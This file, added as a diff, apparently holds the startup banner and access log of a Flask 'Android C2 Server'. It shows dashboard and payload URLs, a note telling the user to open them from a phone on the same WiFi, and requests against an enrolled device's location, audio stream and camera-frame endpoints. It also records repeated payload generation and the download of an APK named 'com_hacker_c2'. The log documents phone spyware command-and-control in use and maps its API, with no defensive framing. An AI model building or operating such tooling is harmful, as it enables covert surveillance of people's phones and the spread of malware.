@@ -1,0 +1,49 @@
+============================================================
+  Android C2 Server
+============================================================
+  Dashboard  : http://10.44.240.111:5000/
+  Payload    : http://10.44.240.111:5000/payload
+  (phone se bhi same WiFi par yehi URL kholna)
+============================================================
+ * Serving Flask app 'server'
+ * Debug mode: off
+WARNING: This is a development server. Do not use it in a production deployment. Use a production WSGI server instead.
+ * Running on all addresses (0.0.0.0)
+ * Running on http://127.0.0.1:5000
+ * Running on http://10.44.240.111:5000
+Press CTRL+C to quit
+127.0.0.1 - - [28/Aug/2026 17:58:42] "GET / HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:42] "GET /payload HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:42] "GET /static/app.js HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:42] "GET /static/style.css HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:42] "GET /api/devices HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:53] "GET /device/dev-adda9b08-3ae HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:53] "GET /api/device/dev-adda9b08-3ae HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:53] "GET /api/device/dev-adda9b08-3ae/tasks HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:53] "GET /api/device/dev-adda9b08-3ae/location HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:53] "GET /api/stream/dev-adda9b08-3ae/audio/list HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:58:53] "GET /api/stream/dev-adda9b08-3ae/frame.jpg HTTP/1.1" 404 -
+127.0.0.1 - - [28/Aug/2026 17:59:54] "POST /api/payload/generate HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:59:54] "GET /api/payload/status/c96e95b961cd HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 17:59:58] "GET /api/payload/status/c96e95b961cd HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:02] "GET /api/payload/status/c96e95b961cd HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:23] "POST /api/payload/generate HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:23] "GET /api/payload/status/e001a9d3bfed HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:27] "GET /api/payload/status/e001a9d3bfed HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:31] "GET /api/payload/status/e001a9d3bfed HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:50] "POST /api/payload/generate HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:50] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:54] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:00:58] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:02] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:06] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:11] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:16] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:20] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:24] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:28] "GET /api/payload/status/feda69a856d9 HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:01:41] "GET /download/com_hacker_c2_9ecf064341.apk HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:03:24] "GET /device/dev-adda9b08-3ae HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:03:51] "GET / HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:03:51] "GET /payload HTTP/1.1" 200 -
+127.0.0.1 - - [28/Aug/2026 18:03:51] "GET /api/devices HTTP/1.1" 200 -
